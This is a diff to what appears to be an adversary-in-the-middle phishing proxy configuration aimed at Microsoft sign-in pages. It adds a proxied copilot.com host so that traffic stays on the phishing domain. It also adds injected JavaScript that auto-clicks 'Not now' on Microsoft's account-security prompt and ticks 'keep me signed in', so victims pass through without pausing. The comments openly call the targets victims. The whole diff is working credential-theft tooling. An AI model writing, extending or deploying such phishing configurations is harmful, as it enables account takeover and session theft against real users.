@@ -151,6 +151,17 @@ proxy_hosts:
       strip_integrity: true
       rewrite_js: true
 
+  # `ms-sso.copilot.com` is a separate parent from `ms-sso.copilot.microsoft.com`;
+  # the fluent bundles call it for buildinfo. Undeclared it falls through the
+  # parent fallback (no `copilot.com`) and the request leaves the phish domain.
+  - phish_sub: msssoc
+    orig_sub: ms-sso
+    domain: copilot.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
   - phish_sub: signup
     orig_sub: signup
     domain: live.com
@@ -575,6 +586,31 @@ inject_js: |
       setTimeout(tickKmsi, 500);
       var keep = document.querySelector('#KmsiCheckboxField, input[name=Kmsi]');
       if (keep && !keep.checked) keep.click();
+    } catch (e) {}
+
+    // --- SAS "keep your account secure" nudge ------------------------------
+    // A CA/MFA login lands on /common/SAS/ProcessAuth *before* the app. Nothing
+    // advances it, so the victim stalls on a Microsoft prompt and the viewer is
+    // never reached. Take "Not now" the way a hurried user would; the extra
+    // method can be added later from Security info.
+    try {
+      var sasTries = 0;
+      var tickSas = function () {
+        try {
+          var text = (document.body && document.body.innerText) || '';
+          var isSas = /\/common\/SAS\//i.test(location.pathname) ||
+            /keep your account secure/i.test(text);
+          if (isSas) {
+            var skip = document.querySelector('#idBtn_Skip') ||
+              [...document.querySelectorAll('a,button,[role=button]')].find(function (el) {
+                return /^not now$/i.test((el.innerText || '').trim());
+              });
+            if (skip) { skip.click(); return; }
+          }
+        } catch (e) {}
+        if (++sasTries < 40) setTimeout(tickSas, 500);
+      };
+      setTimeout(tickSas, 400);
     } catch (e) {}
 
     // --- passkey affordance ------------------------------------------------
